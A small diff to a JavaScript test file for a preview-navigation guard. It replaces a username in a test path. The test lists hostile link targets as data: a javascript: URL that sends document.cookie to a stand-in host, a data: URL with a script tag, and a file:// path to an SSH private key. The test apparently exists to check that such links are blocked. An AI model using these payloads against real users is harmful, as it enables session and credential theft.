@@ -78,7 +78,7 @@ describe('decidePreviewNavigation, схемы вне веба', () => {
     for (const target of [
       'javascript:fetch("https://x.example/"+document.cookie)',
       'data:text/html,<script>1</script>',
-      'file:///C:/Users/Evgen/.ssh/id_rsa',
+      'file:///C:/Users/someone/.ssh/id_rsa',
       'blob:https://docs.example.org/abc'
     ]) {
       expect(decidePreviewNavigation(OPENED, target)).toEqual({
